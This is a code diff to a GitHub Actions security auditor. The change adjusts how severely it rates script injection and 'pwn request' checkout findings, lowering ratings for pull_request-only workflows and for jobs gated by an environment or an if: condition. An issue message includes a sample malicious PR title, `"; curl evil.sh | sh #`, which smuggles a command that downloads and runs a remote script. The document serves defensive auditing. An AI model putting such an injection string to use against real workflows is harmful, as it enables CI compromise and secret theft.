@@ -1,8 +1,9 @@
 import path from 'node:path';
-import fg from 'fast-glob';
+import { repoGlob } from '../utils/repoFiles';
 import { parse } from 'yaml';
 import { fileExists, parseJsonSafe, readFileSafe } from '../utils/security';
 import { issue } from './issue';
+import { auditExposure } from './workflowExposure';
 import type { ConfigIssue, QuickFix, WorkflowReport } from '../types';
 
 // GitHub Actions supply-chain checks modelled on OpenSSF Scorecard's Dangerous-Workflow,
@@ -18,7 +19,7 @@ const RENOVATE_FILES = ['renovate.json', 'renovate.json5', '.renovaterc', '.reno
 
 type Yaml = Record<string, unknown>;
 interface Step { uses?: unknown; run?: unknown; with?: unknown; name?: unknown }
-interface Job { steps?: unknown; permissions?: unknown; uses?: unknown }
+interface Job { steps?: unknown; permissions?: unknown; uses?: unknown; environment?: unknown; if?: unknown }
 
 const asObject = (v: unknown): Yaml => (v && typeof v === 'object' && !Array.isArray(v) ? v as Yaml : {});
 
@@ -46,7 +47,7 @@ function pinCommands(refs: string[]): QuickFix {
 
 /** A dependabot.yml covering the ecosystems this repository actually uses. */
 async function dependabotFile(repoPath: string): Promise<QuickFix> {
-  const found = await fg(['**/package.json', '**/requirements*.txt', '**/pyproject.toml', '**/go.mod', '**/Cargo.toml', '**/Gemfile', '**/composer.json', '**/Dockerfile'],
+  const found = await repoGlob(['**/package.json', '**/requirements*.txt', '**/pyproject.toml', '**/go.mod', '**/Cargo.toml', '**/Gemfile', '**/composer.json', '**/Dockerfile'],
     { cwd: repoPath, ignore: ['**/node_modules/**', '**/.git/**', '**/dist/**', '**/vendor/**', '**/{fixtures,examples,test,tests}/**'], deep: 3, suppressErrors: true });
   const ecosystem = (f: string): string => (f.endsWith('package.json') ? 'npm' : /requirements|pyproject/.test(f) ? 'pip' : f.endsWith('go.mod') ? 'gomod'
     : f.endsWith('Cargo.toml') ? 'cargo' : f.endsWith('Gemfile') ? 'bundler' : f.endsWith('composer.json') ? 'composer' : 'docker');
@@ -70,7 +71,7 @@ export interface WorkflowAnalysis {
 
 /** Audit every GitHub Actions workflow in the repository. */
 export async function analyzeWorkflows(repoPath: string, hasDependencies: boolean): Promise<WorkflowAnalysis> {
-  const workflows = (await fg('.github/workflows/*.{yml,yaml}', { cwd: repoPath, dot: true, suppressErrors: true })).sort();
+  const workflows = (await repoGlob('.github/workflows/*.{yml,yaml}', { cwd: repoPath, dot: true, suppressErrors: true })).sort();
   const issues: ConfigIssue[] = [];
   const unpinned: Array<{ file: string; ref: string; mutableBranch: boolean; line?: number }> = [];
   const noPermissions: string[] = [];
@@ -90,6 +91,9 @@ export async function analyzeWorkflows(repoPath: string, hasDependencies: boolea
     const on = triggers(doc.on ?? doc[true as unknown as string]);
     const privileged = on.filter((t) => t === 'pull_request_target' || t === 'workflow_run');
     const jobs = Object.values(asObject(doc.jobs)).map((j) => asObject(j) as Job);
+    issues.push(...auditExposure(file, content, doc, on));
+    // From a fork, `pull_request` runs with a read-only token and no secrets, so injected code gains little
+    const onlyPullRequest = on.length > 0 && on.every((t) => t === 'pull_request' || t === 'push' || t === 'workflow_dispatch') && on.includes('pull_request');
 
     // ── Token permissions ─────────────────────────────────────────────────
     const topPermissions = doc.permissions;
@@ -127,9 +131,9 @@ export async function analyzeWorkflows(repoPath: string, hasDependencies: boolea
         const injected = script.match(UNTRUSTED_EXPR_RE);
         if (injected) {
           issues.push(issue(
-            'high', 0.8, 'security',
+            onlyPullRequest ? 'medium' : 'high', 0.8, 'security',
             `Script injection: \`${injected[1]}\` is expanded inside a script in ${file}`,
-            `A \`run:\` script in \`${file}\` interpolates \`${injected[1]}\`, which anyone opening an issue or pull request controls. A title like \`"; curl evil.sh | sh #\` runs as code with the workflow's token and secrets.`,
+            `A \`run:\` script in \`${file}\` interpolates \`${injected[1]}\`, which anyone opening an issue or pull request controls. A title like \`"; curl evil.sh | sh #\` runs as code ${onlyPullRequest ? 'in this workflow. Pull requests from forks get a read-only token and no secrets, which limits the damage, but not for branches in this repository' : 'with the workflow\'s token and secrets'}.`,
             `Pass the value through an environment variable instead: \`env: { VALUE: \${{ ${injected[1]} }} }\` and use \`"$VALUE"\` in the script.`,
             { filePath: file, line: lineOf(content, new RegExp(injected[1].replace(/[.*+?^${}()|[\]\\]/g, '\\$&'))), evidence: [`${file}: \${{ ${injected[1]} }} inside run:`],
               fix: { label: 'Pass it through env', language: 'yaml', path: file, content: `- name: ${String(step.name ?? 'Use the value safely')}\n  env:\n    UNTRUSTED: \${{ ${injected[1]} }}\n  run: |\n    echo "$UNTRUSTED"   # quoted shell variable, never re-parsed as code` } },
@@ -140,13 +144,16 @@ export async function analyzeWorkflows(repoPath: string, hasDependencies: boolea
         if (privileged.length > 0 && typeof step.uses === 'string' && /^actions\/checkout@/.test(step.uses)) {
           const ref = String(asObject(step.with).ref ?? '');
           if (PR_HEAD_REF_RE.test(ref)) {
+            // An environment can require a maintainer's approval, and a label or association check filters who gets in
+            const gate = job.environment !== undefined ? 'an `environment`' : /author_association|\.labels|\.login\s*==/.test(String(job.if ?? '')) ? 'an `if:` condition' : null;
             issues.push(issue(
-              'critical', 0.85, 'security',
+              gate ? 'high' : 'critical', gate ? 0.5 : 0.85, 'security',
               `\`${privileged[0]}\` workflow checks out untrusted pull request code: ${file}`,
               `\`${file}\` runs on \`${privileged[0]}\`, which has secrets and a write token, and then checks out the pull request's head. Any fork can open a PR whose build scripts steal those secrets.`,
               'Use the `pull_request` trigger for building PR code, or split the job: build untrusted code without secrets, then act on its artifacts in a separate privileged workflow.',
               { filePath: file, line: lineOf(content, /ref:\s*.*(?:head|refs\/pull)/), evidence: [`on: ${privileged.join(', ')}`, `actions/checkout ref: ${ref}`],
-                whyDoctorDevBelievesThis: 'This is the "pwn request" pattern behind several real-world supply-chain compromises.' },
+                whyDoctorDevBelievesThis: 'This is the "pwn request" pattern behind several real-world supply-chain compromises.',
+                whyUncertain: gate ? `The job is guarded by ${gate}, which may already require a maintainer's approval. It is also safe if the checked-out code is only read, never run.` : undefined },
             ));
           }
         }
